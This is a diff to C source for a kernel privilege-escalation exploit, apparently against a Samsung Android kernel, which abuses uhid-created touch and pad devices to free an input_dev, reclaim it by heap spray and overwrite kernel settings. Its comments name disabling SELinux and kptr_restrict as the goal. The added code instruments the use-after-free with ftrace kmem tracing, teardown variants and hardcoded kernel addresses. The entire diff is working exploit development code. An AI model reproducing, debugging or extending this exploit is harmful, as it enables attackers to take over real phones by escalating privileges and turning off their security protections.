@@ -185,20 +185,19 @@ static int pump_until_start(int fd, long deadline_ms)
     return 0;
 }
 
+/* Minimal touch descriptor: Touch Screen application + Contact Count only.
+ * The touch input_dev must carry no EV_KEY / EV_ABS capabilities when
+ * input_register_device() attaches handlers: on this Samsung kernel the
+ * vendor input-booster handler (input_get_device() in ->connect, no
+ * input_put_device() in ->disconnect) pins every input_dev matched by its
+ * id_table, so a fully-featured touch input never gets freed.  With this
+ * descriptor the booster does not match and the input_dev is released by
+ * the wacom devres teardown, restoring the dangling shared->touch_input. */
 static const unsigned char rdesc_touch[] = {
     0x05, 0x0d, 0x09, 0x04, 0xa1, 0x01, 0x85, 0x01,
-    0x05, 0x0d, 0x09, 0x22, 0xa1, 0x00,
-    0x09, 0x42, 0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
-    0x09, 0x32, 0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
-    0x05, 0x01, 0x09, 0x30,
-    0x16, 0x01, 0x00, 0x26, 0xff, 0x7f,
-    0x75, 0x10, 0x95, 0x01, 0x81, 0x02,
-    0x09, 0x31, 0x26, 0xff, 0x7f, 0x75, 0x10, 0x95, 0x01, 0x81, 0x02,
-    0xc0,
-    0x05, 0x0d, 0x09, 0x39, 0xa1, 0x00,
-    0x06, 0x0d, 0xff, 0x0a, 0x81, 0x09,
-    0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
-    0xc0, 0xc0
+    0x09, 0x54, 0x15, 0x00, 0x25, 0x7f, 0x75, 0x08,
+    0x95, 0x01, 0x81, 0x02,
+    0xc0
 };
 
 static const unsigned char rdesc_pad[] = {
@@ -495,6 +494,8 @@ static int g_dumpcred;
 static unsigned long long g_ftA;
 static unsigned long long g_ftCand[4];
 static int g_ftN;
+static unsigned long long g_pcand[4];
+static int g_pn;
 
 static void cred_cb(const unsigned char *p, size_t total, void *ctx)
 {
@@ -747,6 +748,98 @@ static int store_verified(int padfd, unsigned char *buf,
         usleep(30000);
     }
     return 0;
+}
+
+/* ---- probe: watch kmem records around the destroy + spray window ---- */
+extern unsigned long long g_slide;
+
+struct km_probe {
+    int freed;
+    int recl;
+    int kmalloc_recs;
+    int kfree_recs;
+    int idr_hits;
+    unsigned long long idr_ptr[4];
+    unsigned long long freed_site[4];
+    unsigned long long recl_site[4];
+    unsigned long long recl_req[4];
+    unsigned long long recl_alloc[4];
+    unsigned long long recl_callsite[4];
+};
+
+static void km_probe_cb(const unsigned char *p, size_t total, void *ctx)
+{
+    struct km_probe *c = ctx;
+    unsigned long long ptr = u64(p, 16);
+    int i;
+
+    if (total >= 40) {              /* kmalloc / kmem_cache_alloc */
+        c->kmalloc_recs++;
+        for (i = 0; i < g_ftN && i < 4; i++)
+            if (ptr == g_ftCand[i]) {
+                if (!(c->recl & (1 << i))) {
+                    c->recl_site[i] = ptr;
+                    c->recl_req[i] = u64(p, 24);
+                    c->recl_alloc[i] = u64(p, 32);
+                    c->recl_callsite[i] = u64(p, 8);
+                }
+                c->recl |= 1 << i;
+            }
+    } else {                        /* kfree / kmem_cache_free */
+        c->kfree_recs++;
+        if (u64(p, 8) == 0xffffffc008b81204ULL + g_slide) {
+            if (c->idr_hits < 4)
+                c->idr_ptr[c->idr_hits] = ptr;
+            c->idr_hits++;
+        }
+        for (i = 0; i < g_ftN && i < 4; i++)
+            if (ptr == g_ftCand[i]) {
+                if (!(c->freed & (1 << i)))
+                    c->freed_site[i] = u64(p, 8);
+                c->freed |= 1 << i;
+            }
+    }
+}
+
+/* same walker as trace_scan(), but keeps small records (kfree = 28 bytes) */
+static void trace_scan_min(const unsigned char *raw, long n, size_t min_total,
+                           rec_fn fn, void *ctx)
+{
+    for (long base = 0; base + (long)PAGE <= n; base += PAGE) {
+        unsigned long long commit = u64(raw, base + 8);
+        size_t o = base + 16, end = base + 16 + commit;
+
+        if (end > (size_t)base + PAGE)
+            end = (size_t)base + PAGE;
+        while (o + 4 <= end) {
+            unsigned hdr = u32(raw, o), tl = hdr & 31, td = hdr >> 5;
+            size_t total;
+            int data = 0;
+
+            if (tl == 29) {
+                if (!td)
+                    break;
+                total = 4 + u32(raw, o + 4);
+            } else if (tl == 30 || tl == 31) {
+                total = 8;
+            } else if (tl == 0) {
+                total = 4 + u32(raw, o + 4);
+                data = 1;
+            } else {
+                total = 4 + tl * 4;
+                data = 1;
+            }
+            if (data && total >= min_total) {
+                size_t p = o + (tl == 0 ? 8 : 4);
+
+                if (p + min_total <= end)
+                    fn(raw + p, total, ctx);
+            }
+            if (total < 4)
+                break;
+            o += total;
+        }
+    }
 }
 
 struct pp_ctx {
@@ -1080,7 +1173,7 @@ static int exploit_main(int argc, char **argv)
                         u64(raw3, i3 + 24) == INPUT_DEV_ALLOC &&
                         (u64(raw3, i3 + 8) >> 48) == 0xffffULL) {
                         g_ftA = u64(raw3, i3 + 8);
-                        g_ftCand[g_ftN < 4 ? g_ftN : 3] = g_ftA; if (g_ftN < 4) g_ftN++; printf("[sw] input_dev cand=%#llx", g_ftA); puts("");
+                        g_ftCand[g_ftN < 4 ? g_ftN : 3] = g_ftA; if (g_ftN < 4) g_ftN++; printf("[sw] input_dev cand=%#llx", g_ftA); printf(" site=%#llx", u64(raw3, i3)); puts("");
                     }
                 }
             }
@@ -1088,9 +1181,36 @@ static int exploit_main(int argc, char **argv)
         }
         printf("[sw] touch A=%#llx\n", g_ftA);
     }
+    trace_clear();
+    wr(TR "/tracing_on", "1");
     uhid_create(fp, "ch-pad0", "p1/pad", 0x1102, rdesc_pad,
                 sizeof(rdesc_pad));
     pump_until_start(fp, now_ms() + 2000);
+    wr(TR "/tracing_on", "0");
+    usleep(100000);
+    {
+        unsigned char *rawp = malloc(BUF_BYTES);
+
+        if (rawp) {
+            for (int cp = 0; cp < 8; cp++) {
+                long np = read_cpu(cp, rawp, BUF_BYTES);
+
+                if (np <= 0)
+                    continue;
+                for (size_t ip = 32; ip + 32 <= (size_t)np; ip += 4) {
+                    if (u64(rawp, ip + 16) == INPUT_DEV_REQ &&
+                        u64(rawp, ip + 24) == INPUT_DEV_ALLOC &&
+                        (u64(rawp, ip + 8) >> 48) == 0xffffULL) {
+                        g_pcand[g_pn < 4 ? g_pn : 3] = u64(rawp, ip + 8);
+                        if (g_pn < 4)
+                            g_pn++;
+                        printf("[sw] pad cand=%#llx\n", u64(rawp, ip + 8));
+                    }
+                }
+            }
+            free(rawp);
+        }
+    }
     uhid_create(ft1, "ch-touch1", "p2/touch", 0x1101, rdesc_touch,
                 sizeof(rdesc_touch));
     pump_until_start(ft1, now_ms() + 2000);
@@ -1103,6 +1223,10 @@ static int exploit_main(int argc, char **argv)
     uhid_create(fp2, "ch-pad2", "p3/pad", 0x1102, rdesc_pad,
                 sizeof(rdesc_pad));
     pump_until_start(fp2, now_ms() + 2000);
+    if (getenv("NOLEARN")) {
+        value = 0;
+        puts("[ch] NOLEARN: switch value forced 0");
+    } else {
     value = learn_value(ft, fp, "p1/touch", rep, sizeof(rep));
     printf("[ch] learn1=%d", learn_value(ft1, fp1, "p2/touch", rep, sizeof(rep)));
     puts("");
@@ -1110,6 +1234,14 @@ static int exploit_main(int argc, char **argv)
     puts("");
     printf("[ch] switch value=%d", value);
     puts("");
+        if (value < 0) {
+            /* The TOUCHONOFF pad usage sets is_touch_on absolutely, so the
+             * report always passes SW_MUTE_DEVICE value 0 and never produces a
+             * state change on the touch evdev to read.  0 is the word. */
+            value = 0;
+            puts("[ch] learn fallback value=0");
+        }
+    }
     if (value < 0) {
         puts("[ch] learn failed");
         return 1;
@@ -1119,13 +1251,115 @@ static int exploit_main(int argc, char **argv)
      * store.  The fake is primed so the following pad report lands in the
      * freed input_dev slot; SELinux and kptr_restrict are cleared next. */
     printf("[ch] pre-window: destroy + control store\n");
-    uhid_destroy(ft);
-    close(ft);
-    ft = -1;
     {
         int hit = 0;
 
-        for (int r = 0; r < 8 && !hit; r++) {
+        trace_clear();
+        wr(TR "/tracing_on", "1");
+        {
+            const char *td = getenv("TD");
+            int tdv = td ? atoi(td) : 0;
+
+            printf("[ch] teardown variant TD=%d\n", tdv);
+            if (tdv == 1) {
+                close(ft);
+                ft = -1;
+            } else if (tdv == 2) {
+                uhid_destroy(ft);
+                close(ft);
+                ft = -1;
+                uhid_destroy(fp);
+                close(fp);
+                fp = -1;
+            } else if (tdv == 3) {
+                uhid_destroy(fp);
+                close(fp);
+                fp = -1;
+                uhid_destroy(ft);
+                close(ft);
+                ft = -1;
+            } else if (tdv == 5 || tdv == 6) {
+                int sfd = uhid_open();
+
+                if (tdv == 5)
+                    uhid_create(sfd, "solo-touch", "p9/touch", 0x1101,
+                                rdesc_touch, sizeof(rdesc_touch));
+                else
+                    uhid_create(sfd, "solo-pad", "p9/pad", 0x1102,
+                                rdesc_pad, sizeof(rdesc_pad));
+                pump_until_start(sfd, now_ms() + 2000);
+                uhid_destroy(sfd);
+                close(sfd);
+            } else if (tdv == 4) {
+                uhid_destroy(ft);
+                close(ft);
+                ft = -1;
+                uhid_destroy(ft1);
+                close(ft1);
+                ft1 = -1;
+                uhid_destroy(fp1);
+                close(fp1);
+                fp1 = -1;
+                uhid_destroy(ft2);
+                close(ft2);
+                ft2 = -1;
+                uhid_destroy(fp2);
+                close(fp2);
+                fp2 = -1;
+            } else {
+                uhid_destroy(ft);
+                close(ft);
+                ft = -1;
+            }
+        }
+        spray_drain();
+        build_zero(buf, ctl, value);
+        spray_spread(2048, 40, buf);
+        uhid_input_raw(fp, rep, sizeof(rep));
+        usleep(30000);
+        if (read_int_file("/proc/sys/kernel/perf_event_paranoid") == 0)
+            hit = 1;
+        wr(TR "/tracing_on", "0");
+        usleep(20000);
+        {
+            struct km_probe kp;
+            unsigned char *rawk = malloc(BUF_BYTES);
+
+            memset(&kp, 0, sizeof(kp));
+
+            if (rawk) {
+                for (int ck = 0; ck < 8; ck++) {
+                    long nk = read_cpu(ck, rawk, BUF_BYTES);
+
+                    if (nk > 0)
+                        trace_scan_min(rawk, nk, 24, km_probe_cb, &kp);
+                }
+                free(rawk);
+            }
+            printf("[dbg] kmprobe freed=%#x reclaimed=%#x kfree_recs=%d kmalloc_recs=%d nCand=%d idr_hits=%d\n",
+                   kp.freed, kp.recl, kp.kfree_recs, kp.kmalloc_recs, g_ftN, kp.idr_hits);
+            for (int kk = 0; kk < kp.idr_hits && kk < 4; kk++) {
+                int isp = 0;
+
+                for (int m = 0; m < g_pn && m < 4; m++)
+                    if (g_pcand[m] == kp.idr_ptr[kk])
+                        isp = m + 1;
+                printf("[dbg]  input_dev_release kfree ptr=%#llx padcand=%d\n",
+                       kp.idr_ptr[kk], isp);
+            }
+            for (int kk = 0; kk < g_ftN && kk < 4; kk++) {
+                if (kp.freed & (1 << kk))
+                    printf("[dbg]  cand%d=%#llx kfree_site=%#llx\n", kk,
+                           g_ftCand[kk], kp.freed_site[kk]);
+                if (kp.recl & (1 << kk))
+                    printf("[dbg]  cand%d=%#llx alloc_site=%#llx req=%llu alloc=%llu cs=%#llx\n",
+                           kk, g_ftCand[kk], kp.recl_callsite[kk],
+                           kp.recl_req[kk], kp.recl_alloc[kk], kp.recl_site[kk]);
+            }
+        }
+        printf("[ch] pre ctl round 0 -> %d\n",
+               read_int_file("/proc/sys/kernel/perf_event_paranoid"));
+        for (int r = 1; r < 8 && !hit; r++) {
             spray_drain();
             build_zero(buf, ctl, value);
             spray_spread(2048, 40, buf);
@@ -1137,7 +1371,34 @@ static int exploit_main(int argc, char **argv)
                    read_int_file("/proc/sys/kernel/perf_event_paranoid"));
         }
         if (!hit) {
+            int hv2;
+
             puts("[ch] pre control store failed");
+            hv2 = store_verified(fp, buf, SITE_PARANOID + slide + 4, 1, value);
+            printf("[dbg2] fixed@mlock verified=%d mlock_kb=%d\n", hv2,
+                   read_int_file("/proc/sys/kernel/perf_event_mlock_kb"));
+            {
+                struct km_probe kp2;
+                unsigned char *rk2 = malloc(BUF_BYTES);
+
+                memset(&kp2, 0, sizeof(kp2));
+                trace_clear();
+                wr(TR "/tracing_on", "1");
+                usleep(300000);
+                wr(TR "/tracing_on", "0");
+                usleep(20000);
+                if (rk2) {
+                    for (int ck = 0; ck < 8; ck++) {
+                        long nk = read_cpu(ck, rk2, BUF_BYTES);
+
+                        if (nk > 0)
+                            trace_scan_min(rk2, nk, 24, km_probe_cb, &kp2);
+                    }
+                    free(rk2);
+                }
+                printf("[dbg3] late window idr_hits=%d freed=%#x kfree_recs=%d\n",
+                       kp2.idr_hits, kp2.freed, kp2.kfree_recs);
+            }
             return 1;
         }
     }
